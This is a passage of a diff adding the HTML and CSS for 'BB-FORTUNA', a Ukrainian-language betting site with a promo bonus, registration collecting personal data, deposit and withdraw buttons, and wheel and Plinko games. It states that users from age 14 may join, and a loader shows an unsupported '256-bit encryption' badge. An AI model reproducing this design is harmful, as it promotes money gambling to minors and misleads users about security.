@@ -1,0 +1,2211 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>BB-FORTUNA</title>
+    <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;600;700&display=swap" rel="stylesheet">
+
+    <style>
+/* ЕКРАН ЗАВАНТАЖЕННЯ */
+.game-loader {
+    position: fixed;
+    top: 0; left: 0; width: 100%; height: 100%;
+    background: #000;
+    z-index: 9999;
+    display: none;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+}
+
+.loader-logo {
+    font-size: 32px;
+    font-weight: 900;
+    color: var(--gold);
+    letter-spacing: 5px;
+    text-shadow: 0 0 20px rgba(252, 211, 77, 0.5);
+    margin-bottom: 30px;
+    animation: pulse 1.5s infinite;
+}
+
+.loader-spinner {
+    width: 60px; height: 60px;
+    border: 3px solid rgba(252, 211, 77, 0.1);
+    border-top: 3px solid var(--gold);
+    border-radius: 50%;
+    animation: spin 1s linear infinite;
+}
+
+.loader-code-text {
+    margin-top: 25px;
+    font-family: 'Courier New', monospace;
+    font-size: 10px;
+    color: #4ade80; /* Зелений код */
+    opacity: 0.7;
+    height: 40px;
+    max-width: 250px;
+}
+
+@keyframes pulse {
+    0% { transform: scale(1); opacity: 0.8; }
+    50% { transform: scale(1.05); opacity: 1; }
+    100% { transform: scale(1); opacity: 0.8; }
+}
+
+@keyframes spin {
+    to { transform: rotate(360deg); }
+}
+        :root {
+--gold: linear-gradient(135deg, #d4af37 0%, #f9e29c 50%, #b8860b 100%);
+--gold-solid: #d4af37;
+--dark-bg: #0a0a0a; /* Чистий преміальний чорний */
+
+            --border: rgba(255, 255, 255, 0.15);
+            --error: #ff5f5f;
+            --success: #4ade80;
+        }
+
+        * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+
+body {
+    margin: 0;
+    padding: 0;
+    /* Глибокий чорний з ледь помітним градієнтом */
+    background: radial-gradient(circle at center, #0a0a0a 0%, #000000 100%);
+    background-size: 400% 400%;
+    animation: darkWaves 15s ease infinite; /* Анімація руху фону */
+    color: #fff;
+    font-family: 'Montserrat', sans-serif;
+    overflow-x: hidden;
+    min-height: 100vh;
+}
+
+/* Анімація для "живого" фону */
+@keyframes darkWaves {
+    0% { background-position: 0% 50%; }
+    50% { background-position: 100% 50%; }
+    100% { background-position: 0% 50%; }
+}
+
+
+/* Спеціальне виправлення для поля дати та селектора */
+input[type="date"], select {
+    width: 100% !important;
+    margin: 0 !important;
+    padding: 16px !important;
+    box-sizing: border-box !important; /* Важливо: щоб padding не розширював ширину */
+    appearance: none; /* Прибирає системні стилі */
+    -webkit-appearance: none;
+    background: rgba(255,255,255,0.05) !important;
+}
+
+.reg-grid {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 10px;
+    width: 100%;
+}
+
+/* Щоб на мобільних картка не прилипала до країв */
+.screen {
+    padding: 100px 15px 40px; 
+    height: auto; /* Дозволяємо екрану рости вниз */
+    min-height: 100vh;
+}
+header {
+    position: fixed;
+    top: 0;
+    width: 100%;
+    height: 75px;
+    /* Скляний фон з легким відблиском */
+    background: rgba(255, 255, 255, 0.03) !important;
+    
+    /* ЕФЕКТ ЛУПИ ТА ЗАЛОМЛЕННЯ: */
+    /* 1. Розмиття (як у товстого скла) */
+    backdrop-filter: blur(8px) saturate(150%) brightness(110%) !important;
+    -webkit-backdrop-filter: blur(3px) saturate(150%) brightness(110%) !important;
+    
+    /* 2. Тонка рамка, що імітує край лінзи */
+    border-bottom: 1px solid rgba(212, 175, 55, 0.4) !important;
+    border-top: 1px solid rgba(255, 255, 255, 0.05) !important;
+    
+    /* 3. Внутрішня тінь для об'єму */
+    box-shadow: inset 0 0 20px rgba(255, 255, 255, 0.05), 0 10px 30px rgba(0,0,0,0.5) !important;
+
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    z-index: 1000;
+    transition: 0.3s ease;
+}
+
+
+       .logo {
+    font-family: 'Cinzel', serif; /* Якщо цей шрифт підключено */
+    font-size: 24px;
+    font-weight: 700;
+    color: #d4af37 !important;
+    letter-spacing: 5px;
+    text-transform: uppercase;
+    /* Ефект легкого золотого сяйва тексту */
+    text-shadow: 0 0 10px rgba(212, 175, 55, 0.5);
+}
+
+        .screen {
+            display: none; width: 100%; height: 100%;
+            padding: 90px 20px 20px; flex-direction: column; align-items: center; justify-content: center;
+        }
+
+        .active-screen { display: flex; animation: fadeIn 0.5s ease; }
+.glass-card {
+    background: #0f0f0f !important; /* Глибокий чорний колір */
+    backdrop-filter: blur(25px);
+    border: 1px solid rgba(212, 175, 55, 0.3) !important; /* Золотистий тонкий контур */
+    border-radius: 4px !important; /* Майже гострі кути */
+    padding: 30px 25px;
+    width: 100%;
+    max-width: 400px;
+    text-align: center;
+    /* Ефект підсвітки: перший колір - тінь, другий - золоте сяйво */
+    box-shadow: 0 10px 40px rgba(0,0,0,0.8), 0 0 20px rgba(212, 175, 55, 0.1) !important;
+}
+
+
+        h1 { font-size: 22px; margin-bottom: 15px; color: var(--gold); }
+        p { font-size: 14px; line-height: 1.5; margin: 8px 0; font-weight: 400; opacity: 0.9; }
+
+        .input-group { width: 100%; margin-top: 20px; }
+
+        input {
+            width: 100%; padding: 16px; margin-bottom: 12px;
+            background: rgba(255,255,255,0.05); border: 1px solid var(--border);
+            border-radius: 12px; color: #fff; text-align: center; font-size: 15px;
+            transition: 0.3s;
+        }
+
+        input {
+    width: 100%;
+    padding: 16px;
+    margin-bottom: 12px;
+    background: rgba(255, 255, 255, 0.03) !important; /* Майже прозорі */
+    border: 1px solid rgba(212, 175, 55, 0.2) !important; /* Тонка золота рамка */
+    border-radius: 2px;
+    color: #fff;
+    text-align: center;
+    font-size: 15px;
+    transition: 0.3s;
+}
+
+input:focus {
+    border-color: #d4af37 !important; /* Яскравіше золото при натисканні */
+    outline: none;
+    background: rgba(255, 255, 255, 0.07) !important;
+}
+
+
+        .btn {
+            width: 100%; padding: 18px; border-radius: 50px; border: none;
+            font-weight: 700; text-transform: uppercase; cursor: pointer;
+            transition: 0.3s; font-size: 14px; margin-top: 10px;
+        }
+
+        .btn-gold {
+            background: linear-gradient(135deg, #fcd34d, #b45309);
+            color: #000; box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+        }
+
+        .btn-gold:disabled { opacity: 0.3; cursor: not-allowed; transform: scale(1) !important; }
+
+        #promo-status { height: 40px; display: flex; align-items: center; justify-content: center; font-size: 13px; }
+        .msg-err { color: var(--error); }
+        .msg-ok { color: var(--success); }
+
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+/* PREMIUM WHEEL DESIGN */
+.game-container {
+    width: 100%;
+    max-width: 400px;
+    background: rgba(15, 23, 42, 0.9);
+    backdrop-filter: blur(20px);
+    border: 1px solid rgba(252, 211, 77, 0.2);
+    border-radius: 30px;
+    padding: 20px;
+    text-align: center;
+    box-shadow: 0 20px 50px rgba(0,0,0,0.5);
+}
+
+.wheel-box {
+    position: relative;
+    width: 300px;
+    height: 300px;
+    margin: 20px auto;
+}
+
+.wheel-flare {
+    position: absolute;
+    top: 50%; left: 50%;
+    transform: translate(-50%, -50%);
+    width: 340px; height: 340px;
+    background: radial-gradient(circle, rgba(252,211,77,0.15) 0%, transparent 70%);
+    z-index: 1;
+}
+
+#wheel-canvas {
+    position: relative;
+    z-index: 5;
+    border-radius: 50%;
+    border: 6px solid #1e293b;
+    box-shadow: 0 0 30px rgba(0,0,0,0.8);
+    transition: transform 4s cubic-bezier(0.1, 0, 0, 1);
+}
+
+.wheel-arrow {
+    position: absolute;
+    top: -15px; left: 50%;
+    transform: translateX(-50%);
+    width: 35px; height: 45px;
+    background: linear-gradient(135deg, #fcd34d, #b45309);
+    clip-path: polygon(0% 0%, 100% 0%, 50% 100%);
+    z-index: 10;
+    filter: drop-shadow(0 5px 5px rgba(0,0,0,0.5));
+}
+
+/* BETTING PANEL */
+.bet-selector {
+    display: grid;
+    grid-template-columns: repeat(4, 1fr);
+    gap: 10px;
+    margin: 20px 0;
+}
+
+.bet-btn {
+    background: rgba(255,255,255,0.05);
+    border: 1px solid rgba(255,255,255,0.1);
+    border-radius: 12px;
+    padding: 12px 5px;
+    color: #fff;
+    font-size: 12px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: 0.3s;
+}
+
+.bet-btn.active {
+    background: var(--gold);
+    color: #000;
+    border-color: var(--gold);
+    box-shadow: 0 0 15px rgba(252, 211, 77, 0.4);
+}
+
+.info-bar {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    background: rgba(0,0,0,0.4);
+    padding: 10px 15px;
+    border-radius: 15px;
+    margin-bottom: 15px;
+}
+#plinko-canvas {
+    display: block;
+    margin: 15px auto;
+    background: #0f172a;
+    border-radius: 20px;
+    border: 1px solid #1e293b;
+    max-width: 95%; /* Щоб не вилазило на малих екранах */
+}
+/* Елітний шрифт для заголовків */
+@import url('https://fonts.googleapis.com/css2?family=Cinzel:wght@400;700&display=swap');
+
+.elite-text {
+    font-family: 'Cinzel', serif;
+    letter-spacing: 3px;
+    background: linear-gradient(to right, #d4af37, #f9e29c, #d4af37);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    font-weight: 700;
+}
+
+/* Картки банків у стилі "Black Card" */
+.bank-card {
+    background: linear-gradient(135deg, rgba(30, 30, 30, 1), rgba(15, 15, 15, 1));
+    border: 1px solid rgba(212, 175, 55, 0.2);
+    border-radius: 12px;
+    padding: 15px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    transition: 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+    cursor: pointer;
+}
+
+.bank-card:hover {
+    border-color: #d4af37;
+    transform: translateY(-3px);
+    box-shadow: 0 10px 25px rgba(0,0,0,0.5);
+}
+/* --- ГЛОБАЛЬНЕ ВИРІВНЮВАННЯ СТИЛЮ (ВСТАВИТИ В КІНЕЦЬ STYLE) --- */
+
+/* 1. Уніфікація всіх кнопок: прибираємо закруглення та додаємо золото */
+.btn, .btn-gold, .bet-btn, 
+#hero-btn, #reg-final-btn, #spin-main-btn, #plinko-drop-btn,
+button[onclick] {
+    border-radius: 2px !important; /* Робимо всі кнопки прямокутними */
+    text-transform: uppercase !important;
+    letter-spacing: 2px !important;
+    font-weight: 700 !important;
+    border: none !important;
+    transition: all 0.3s ease !important;
+    min-height: 50px;
+    cursor: pointer;
+}
+
+/* 2. Стиль для головних золотих кнопок */
+.btn-gold, #hero-btn, #reg-final-btn, #spin-main-btn, #plinko-drop-btn {
+    background: linear-gradient(135deg, #d4af37 0%, #f9e29c 50%, #b8860b 100%) !important;
+    color: #000 !important;
+    box-shadow: 0 4px 15px rgba(212, 175, 55, 0.3) !important;
+}
+
+/* 3. Стиль для другорядних кнопок (Вийти, Назад, Ставки) */
+.btn:not(.btn-gold), .bet-btn, button[onclick*="nav"], button[onclick*="logout"] {
+    background: rgba(0, 0, 0, 0.6) !important;
+    border: 1px solid rgba(212, 175, 55, 0.4) !important;
+    color: #fff !important;
+    backdrop-filter: blur(5px);
+}
+
+/* 4. Виправлення полів вводу (щоб теж були прямокутні та солідні) */
+input, select, textarea {
+    border-radius: 2px !important;
+    border: 1px solid rgba(212, 175, 55, 0.2) !important;
+    background: rgba(255, 255, 255, 0.03) !important;
+    color: #fff !important;
+    padding: 15px !important;
+}
+
+/* 5. Активна ставка в іграх */
+.bet-btn.active {
+    background: #d4af37 !important;
+    color: #000 !important;
+    box-shadow: 0 0 10px rgba(212, 175, 55, 0.5) !important;
+}
+/* КЛАС ДЛЯ "ВАЖКОГО" ЗОЛОТА */
+.btn-gold, #hero-btn, #reg-final-btn, #spin-main-btn, #plinko-drop-btn {
+    background: linear-gradient(145deg, #f9e29c 0%, #d4af37 20%, #b8860b 50%, #d4af37 80%, #f9e29c 100%) !important;
+    background-size: 200% auto !important;
+    color: #000 !important;
+    border: 1px solid rgba(255, 255, 255, 0.3) !important;
+    box-shadow: 
+        0 4px 15px rgba(0, 0, 0, 0.4), 
+        inset 0 1px 1px rgba(255, 255, 255, 0.5) !important; /* Внутрішня лінія для об'єму */
+    text-shadow: 0 1px 0 rgba(255, 255, 255, 0.3) !important;
+    font-size: 14px !important;
+    height: 55px !important;
+}
+
+.btn-gold:hover {
+    background-position: right center !important; /* Анімація переливу при наведенні */
+    transform: translateY(-2px);
+    box-shadow: 0 6px 20px rgba(212, 175, 55, 0.4) !important;
+}
+/* 1. ДЕТАЛІЗАЦІЯ ШРИФТІВ ТА ТЕКСТУ */
+h1, h2, h3, .logo, .balance-amount {
+    background: linear-gradient(to bottom, #f9e29c 0%, #d4af37 50%, #b8860b 100%);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    filter: drop-shadow(0 2px 4px rgba(0,0,0,0.5));
+    font-weight: 900 !important;
+    text-transform: uppercase;
+}
+
+/* 2. ПЕРЕТВОРЕННЯ ВСІХ РАМОК НА "ЗОЛОТИЙ ДРІТ" */
+hr, .border-bottom, .separator {
+    border: none !important;
+    height: 1px !important;
+    background: linear-gradient(90deg, transparent, #d4af37, transparent) !important;
+    margin: 20px 0;
+}
+
+/* 3. ОФОРМЛЕННЯ ІКОНОК (РОБИМО ЇХ ЗОЛОТИМИ) */
+i, svg, .icon {
+    filter: drop-shadow(0 0 5px rgba(212, 175, 55, 0.4));
+    color: #d4af37 !important;
+}
+
+/* 4. МАКСИМАЛЬНО КРУТЕ МЕРЕХТІННЯ ДЛЯ КНОПОК (ПОКРАЩЕНО) */
+.btn-gold, #spin-main-btn, #hero-btn {
+    border: 1px solid rgba(255, 255, 255, 0.4) !important;
+    outline: 2px solid transparent;
+    outline-offset: 2px;
+    transition: all 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275) !important;
+}
+
+.btn-gold:hover {
+    outline: 2px solid #d4af37;
+    box-shadow: 0 0 30px rgba(212, 175, 55, 0.6) !important;
+    letter-spacing: 4px !important; /* Текст розсувається при наведенні - дуже елітно */
+}
+
+/* 5. ЕФЕКТ "ЖИВОЇ" ПІДСВІТКИ ПРИ НАТИСКАННІ */
+.btn:active {
+    transform: scale(0.95) !important;
+    filter: brightness(1.5) contrast(1.2) !important;
+}
+
+/* 6. СКРОЛЛБАР (СМУГА ПРОКРУТКИ) - ВАЖЛИВА ДЕТАЛЬ */
+::-webkit-scrollbar {
+    width: 6px;
+}
+::-webkit-scrollbar-track {
+    background: #000;
+}
+::-webkit-scrollbar-thumb {
+    background: linear-gradient(#b8860b, #f9e29c);
+    border-radius: 10px;
+}
+
+    </style>
+</head>
+<body>
+<div id="intro-slider">
+    <div class="intro-content">
+        <span class="intro-logo">BB-FORTUNA</span>
+        <div class="intro-line"></div>
+        <p class="intro-sub">Твій успіх починається зараз</p>
+    </div>
+</div>
+
+<div class="luxury-bg">
+    <div class="scanline"></div>
+    <div class="light-beams"></div>
+</div>
+<div class="dark-overlay"></div>
+
+<div id="game-preloader" class="game-loader">
+    <div style="font-size: 10px; color: var(--gold); margin-bottom: 10px; letter-spacing: 2px;">BB-FORTUNA PRESENTS</div>
+    <div class="loader-logo">WHEEL OF FORTUNE</div>
+    <div class="loader-spinner"></div>
+    <div id="loader-status" class="loader-code-text"></div>
+    <div style="margin-top: 20px; font-size: 9px; opacity: 0.4;">SECURE ENCRYPTION 256-BIT</div>
+</div>
+<div id="plinko-preloader" class="game-loader" style="background: radial-gradient(circle, #0f172a 0%, #000 100%);">
+    <div style="font-size: 10px; color: #4ade80; margin-bottom: 10px; letter-spacing: 3px;">INITIALIZING QUANTUM GRID</div>
+    <div id="plinko-loader-crystal" style="font-size: 60px; filter: drop-shadow(0 0 20px #4ade80); margin: 20px; animation: crystalFloat 2s ease-in-out infinite;">💎</div>
+    <div style="width: 200px; height: 2px; background: rgba(74, 222, 128, 0.1); border-radius: 2px; overflow: hidden;">
+        <div id="plinko-progress-bar" style="width: 0%; height: 100%; background: #4ade80; box-shadow: 0 0 10px #4ade80; transition: width 0.3s;"></div>
+    </div>
+    <div id="plinko-loader-text" style="margin-top: 15px; font-size: 12px; color: #4ade80; font-family: 'Courier New', monospace; opacity: 0.8;">LOADING CRYSTALS...</div>
+</div>
+
+<style>
+<link href="https://fonts.googleapis.com/css2?family=Cinzel:wght@700&family=Montserrat:wght@300;400;700&display=swap" rel="stylesheet">
+
+canvas {
+    background-color: #000000 !important;
+    background: #000000 !important;
+}
+
+.game-container, .wheel-container, .plinko-container {
+    background-color: #050505 !important;
+    background: #050505 !important;
+}
+
+@keyframes crystalFloat {
+    0%, 100% { transform: translateY(0) scale(1); filter: drop-shadow(0 0 10px #4ade80); }
+    50% { transform: translateY(-15px) scale(1.1); filter: drop-shadow(0 0 30px #4ade80); }
+}
+.dark-overlay {
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    /* Ефект дуже темного диму */
+    background: url('https://www.transparenttextures.com/patterns/asfalt-dark.png'); 
+    opacity: 0.2;
+    pointer-events: none; /* Щоб не заважало натискати кнопки */
+    z-index: -1;
+    animation: drift 60s linear infinite;
+}
+
+@keyframes drift {
+    from { background-position: 0 0; }
+    to { background-position: 1000px 1000px; }
+}
+#intro-slider {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: #000;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    z-index: 10000;
+    transition: transform 0.8s cubic-bezier(0.77, 0, 0.175, 1);
+}
+
+.intro-content {
+    text-align: center;
+}
+
+.intro-logo {
+    font-size: 32px;
+    font-weight: 900;
+    letter-spacing: 8px;
+    color: #d4af37;
+    display: block;
+    margin-bottom: 10px;
+}
+
+.intro-line {
+    width: 0;
+    height: 2px;
+    background: #d4af37;
+    margin: 0 auto;
+    animation: line-grow 1.5s forwards;
+}
+
+.intro-sub {
+    color: #555;
+    font-size: 12px;
+    margin-top: 15px;
+    letter-spacing: 2px;
+    text-transform: uppercase;
+}
+
+@keyframes line-grow {
+    to { width: 100px; }
+}
+
+/* Анімація виходу (слайд вгору) */
+.slide-exit {
+    transform: translateY(-100%);
+}
+</style>
+
+<header><div class="logo">BB-FORTUNA</div></header>
+<div id="screen-hero" class="screen active-screen">
+    <div class="glass-card">
+        <h1 style="font-size: 24px;">🎄 Вітаємо у BB-Fortuna</h1>
+        
+        <div style="margin: 20px 0; text-align: center;">
+            <p>❄️ Преміальний новорічний простір інтерактивних розваг</p>
+            <p>🎮 Грайте, насолоджуйтесь процесом та відкривайте святкові бонуси</p>
+            <p>🎁 Активуйте промокод і отримайте 100 грн на ігровий гаманець</p>
+            <p>✨ Почніть свою святкову пригоду вже зараз</p>
+        </div>
+
+        <div class="input-group">
+            <input type="text" id="promo-field" placeholder="Введіть новорічний промокод">
+            <div id="promo-status" style="min-height: 40px; margin-top: 5px;"></div>
+            
+            <button id="hero-btn" class="btn btn-gold" disabled onclick="nav('screen-reg')">
+                Далі
+            </button>
+        </div>
+    </div>
+</div>
+<div id="screen-reg" class="screen">
+    <div class="glass-card" style="max-width: 450px; padding: 25px;">
+        <h1 style="font-size: 22px; margin-bottom: 20px;">🔐 Реєстрація</h1>
+        
+        <div class="reg-grid">
+            <input type="text" id="reg-surname" placeholder="Прізвище *">
+            <input type="text" id="reg-name" placeholder="Ім'я *">
+            
+            <div style="grid-column: span 2; text-align: left;">
+                <label style="font-size: 11px; margin-left: 10px; color: var(--gold); display: block; margin-bottom: 5px;">Дата народження *</label>
+                <input type="date" id="reg-date">
+            </div>
+
+            <input type="text" id="reg-login" placeholder="Логін *" style="grid-column: span 2;">
+
+            <select id="reg-soc-type">
+                <option value="Instagram">Instagram</option>
+                <option value="Telegram" selected>Telegram</option>
+                <option value="TikTok">TikTok</option>
+            </select>
+            <input type="text" id="reg-soc-link" placeholder="Посилання на соцмережу *">
+
+            <input type="tel" id="reg-phone" placeholder="Номер телефону *" style="grid-column: span 2;">
+            
+            <input type="password" id="reg-pass" placeholder="Пароль *">
+            <input type="password" id="reg-pass-confirm" placeholder="Підтвердити пароль *">
+
+            <input type="text" id="reg-promo-display" placeholder="Промокод" style="grid-column: span 2; border-color: var(--gold); opacity: 0.8;" readonly>
+        </div>
+
+        <p style="font-size: 11px; color: rgba(255,255,255,0.6); margin: 20px 0 10px;">
+            🔞 Доступ до платформи дозволено лише особам, які досягли 14 років.
+        </p>
+
+        <div id="reg-msg" style="min-height: 25px; font-size: 13px; margin-bottom: 10px;"></div>
+
+        <button id="reg-final-btn" class="btn btn-gold" onclick="processRegistration()">Зареєструватись</button>
+    </div>
+</div>
+<div id="screen-menu" class="screen">
+    <div class="glass-card" style="max-width: 500px;">
+        
+        <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 20px;">
+            <div onclick="nav('screen-profile')" style="cursor: pointer; display: flex; align-items: center; gap: 10px;">
+                <div style="background: var(--gold); color: #000; width: 38px; height: 38px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-weight: 700; box-shadow: 0 0 10px rgba(252, 211, 77, 0.5);">U</div>
+                <div style="text-align: left;">
+                    <div style="font-size: 10px; opacity: 0.6; line-height: 1;">ПРОФІЛЬ</div>
+                    <span id="menu-user-login" style="font-weight: 600; color: var(--gold); font-size: 14px;">Користувач</span>
+                </div>
+            </div>
+            <button onclick="logout()" style="background: rgba(255, 95, 95, 0.1); border: 1px solid var(--error); color: var(--error); padding: 8px 15px; border-radius: 12px; font-size: 11px; font-weight: 700; cursor: pointer;">ВИЙТИ</button>
+        </div>
+
+        <div style="display: flex; justify-content: space-between; margin-bottom: 25px; gap: 12px;">
+            <div style="background: rgba(255,255,255,0.03); border: 1px solid var(--border); padding: 15px; flex: 1; border-radius: 20px; text-align: left;">
+                <div style="font-size: 10px; opacity: 0.6; margin-bottom: 5px;">ІГРОВИЙ БАЛАНС</div>
+                <div style="font-size: 22px; color: var(--gold); font-weight: 800;"><span id="val-balance">0</span> <small style="font-size: 12px;">грн</small></div>
+            </div>
+            <div style="background: rgba(255,255,255,0.03); border: 1px solid var(--border); padding: 15px; flex: 1; border-radius: 20px; text-align: left;">
+                <div style="font-size: 10px; opacity: 0.6; margin-bottom: 5px;">ГАМАНЕЦЬ</div>
+                <div style="font-size: 22px; color: var(--success); font-weight: 800;"><span id="val-wallet">100</span> <small style="font-size: 12px;">грн</small></div>
+            </div>
+        </div>
+
+        <div style="text-align: center; margin: -10px 0 20px;">
+            <span onclick="openTransfer()" style="font-size: 11px; color: var(--gold); cursor: pointer; text-decoration: underline; opacity: 0.8;">🔄 Переказати на гаманець</span>
+        </div>
+<div style="text-align: center; margin-bottom: 20px;">
+    <span onclick="nav('screen-reviews')" style="font-size: 11px; opacity: 0.6; cursor: pointer;">
+        Що кажуть інші? <b style="color: var(--gold); text-decoration: underline;">Відгуки →</b>
+    </span>
+</div>
+<div class="history-section">
+    <button id="main-history-btn">
+        <span class="icon">📜</span> Історія транзакцій
+    </button>
+</div>
+
+<div id="history-modal" class="modal-overlay">
+    <div class="modal-content">
+        <div class="modal-header">
+            <button id="modal-back-btn">← Назад</button>
+            <h2 class="modal-title">Транзакції</h2>
+        </div>
+        <div class="modal-body" style="max-height: 300px; overflow-y: auto;">
+            <table class="history-table">
+                <thead>
+                    <tr>
+                        <th style="text-align: left; color: #d4af37;">Час</th>
+                        <th style="text-align: left; color: #d4af37;">Дія</th>
+                        <th style="text-align: right; color: #d4af37;">Сума</th>
+                    </tr>
+                </thead>
+                <tbody id="history-rows">
+                    <tr>
+                        <td colspan="3" style="text-align:center; padding: 20px; opacity: 0.5;">Історія порожня</td>
+                    </tr>
+                </tbody>
+            </table>
+        </div>
+    </div>
+</div>
+
+
+        <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 12px; margin-bottom: 30px;">
+            <button class="btn btn-gold" style="padding: 15px; font-size: 12px;" onclick="nav('screen-deposit-amount')">ПОПОВНИТИ</button>
+            <button class="btn" style="padding: 15px; font-size: 12px; background: rgba(255,255,255,0.05); color: #fff; border: 1px solid var(--border);" onclick="nav('screen-withdraw')">ВИВЕСТИ</button>
+        </div>
+
+        <h2 style="font-size: 16px; margin-bottom: 20px; text-transform: uppercase; letter-spacing: 2px; opacity: 0.8;">🎰 ОБЕРІТЬ ГРУ🎰</h2>
+        
+        <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 15px;">
+            <div class="game-card" onclick="startWheelGame()">
+                <div style="font-size: 45px;">🎡</div>
+                <div style="font-size: 12px; font-weight: 700; margin-top: 12px; color: var(--gold);">WHEEL OF FORTUNE</div>
+            </div>
+ <div class="game-card" onclick="startPlinkoGame()">
+    <div style="font-size: 45px;">💎</div>
+    <div style="font-size: 12px; font-weight: 700; margin-top: 12px; color: #4ade80;">PLINKO CRYSTAL</div>
+</div>
+        </div>
+    </div>
+</div>
+
+<div id="screen-profile" class="screen">
+    <div class="glass-card" style="max-width: 450px; text-align: left; position: relative;">
+        <h1 style="text-align: center; font-size: 22px; margin-bottom: 20px;">👤 Мій профіль</h1>
+        
+        <button class="btn" style="position: absolute; top: 15px; left: 15px; width: 35px; height: 35px; padding: 0; margin: 0; background: rgba(255,255,255,0.1); border-radius: 50%; display: flex; align-items: center; justify-content: center; border: 1px solid var(--border);" onclick="nav('screen-menu')">←</button>
+
+        <div id="profile-display">
+            <div style="background: rgba(255,255,255,0.03); padding: 15px; border-radius: 15px; border: 1px solid var(--border);">
+                <div style="margin-bottom: 12px;">
+                    <label style="font-size: 10px; color: var(--gold); opacity: 0.8;">ЛОГІН (ID):</label>
+                    <div id="view-login" style="font-weight: 700; font-size: 16px;">-</div>
+                </div>
+                <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-bottom: 12px;">
+                    <div>
+                        <label style="font-size: 10px; opacity: 0.6;">ІМ'Я:</label>
+                        <div id="view-name">-</div>
+                    </div>
+                    <div>
+                        <label style="font-size: 10px; opacity: 0.6;">ПРІЗВИЩЕ:</label>
+                        <div id="view-surname">-</div>
+                    </div>
+                </div>
+                <div style="margin-bottom: 12px;">
+                    <label style="font-size: 10px; opacity: 0.6;">ДАТА НАРОДЖЕННЯ:</label>
+                    <div id="view-date">-</div>
+                </div>
+                <div style="margin-bottom: 12px;">
+                    <label style="font-size: 10px; opacity: 0.6;">ТЕЛЕФОН:</label>
+                    <div id="view-phone">-</div>
+                </div>
+                <div style="margin-bottom: 5px;">
+                    <label style="font-size: 10px; opacity: 0.6;">СОЦМЕРЕЖА:</label>
+                    <div id="view-soc">-</div>
+                </div>
+            </div>
+
+            <button class="btn btn-gold" style="margin-top: 20px;" onclick="enableProfileEdit()">РЕДАГУВАТИ ДАНІ</button>
+        </div>
+
+        <div id="profile-edit" style="display: none;">
+            <div class="reg-grid">
+                <input type="text" id="edit-surname" placeholder="Прізвище">
+                <input type="text" id="edit-name" placeholder="Ім'я">
+                <input type="date" id="edit-date" style="grid-column: span 2;">
+                <input type="text" id="edit-login" placeholder="Логін" style="grid-column: span 2;">
+                <select id="edit-soc-type">
+                    <option value="Instagram">Instagram</option>
+                    <option value="Telegram">Telegram</option>
+                    <option value="TikTok">TikTok</option>
+                </select>
+                <input type="text" id="edit-soc-link" placeholder="Посилання">
+                <input type="tel" id="edit-phone" placeholder="Телефон" style="grid-column: span 2;">
+            </div>
+            
+            <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 20px;">
+                <button class="btn btn-gold" onclick="saveProfileChanges()">ЗБЕРЕГТИ</button>
+                <button class="btn" style="background: rgba(255,255,255,0.1);" onclick="cancelProfileEdit()">СКАСУВАТИ</button>
+            </div>
+        </div>
+
+        <button class="btn" style="margin-top: 15px; background: transparent; border: 1px solid var(--border); font-size: 11px; opacity: 0.6;" onclick="nav('screen-menu')">ПОВЕРНУТИСЬ ДО ІГОР</button>
+    </div>
+</div>
+
+<style>
+    /* Додай ці стилі у свій блок <style>, щоб реєстрація виглядала рівно */
+    .reg-grid {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 12px;
+    }
+    .reg-grid input, .reg-grid select {
+        margin-bottom: 0 !important;
+        width: 100%;
+        box-sizing: border-box;
+    }
+    select {
+        background: rgba(0,0,0,0.4);
+        border: 1px solid var(--border);
+        border-radius: 12px;
+        color: #fff;
+        padding: 16px;
+        font-family: inherit;
+    }
+.game-card {
+    background: rgba(255,255,255,0.05);
+    border: 1px solid var(--border);
+    border-radius: 20px;
+    padding: 20px;
+    cursor: pointer;
+    transition: 0.3s;
+}
+.game-card:active {
+    transform: scale(0.95);
+    background: rgba(252, 211, 77, 0.1);
+}
+/* --- THE ULTIMATE OVERHAUL --- */
+
+:root {
+    --gold: #ffcc00;
+    --gold-dark: #b8860b;
+    --neon-glow: 0 0 15px rgba(255, 204, 0, 0.5), 0 0 30px rgba(255, 204, 0, 0.2);
+}
+
+body {
+    background: #000 !important;
+    color: #fff !important;
+    font-family: 'Orbitron', sans-serif; /* Потрібно підключити шрифт або замінити на sans-serif */
+    overflow-x: hidden;
+}
+
+/* ЖИВИЙ ФОН */
+.luxury-bg {
+    position: fixed;
+    top: 0; left: 0; width: 100%; height: 100%;
+    background: radial-gradient(circle at 50% 50%, #1a1a1a 0%, #000 100%);
+    z-index: -2;
+}
+
+.light-beams {
+    position: absolute;
+    width: 100%; height: 100%;
+    background: repeating-linear-gradient(45deg, transparent, transparent 100px, rgba(255, 204, 0, 0.03) 100px, rgba(255, 204, 0, 0.03) 200px);
+    animation: slide 20s linear infinite;
+}
+
+@keyframes slide { from { background-position: 0 0; } to { background-position: 1000px 1000px; } }
+
+/* СКАНУЮЧА ЛІНІЯ (ЕФЕКТ ЕКРАНУ) */
+.scanline {
+    position: fixed;
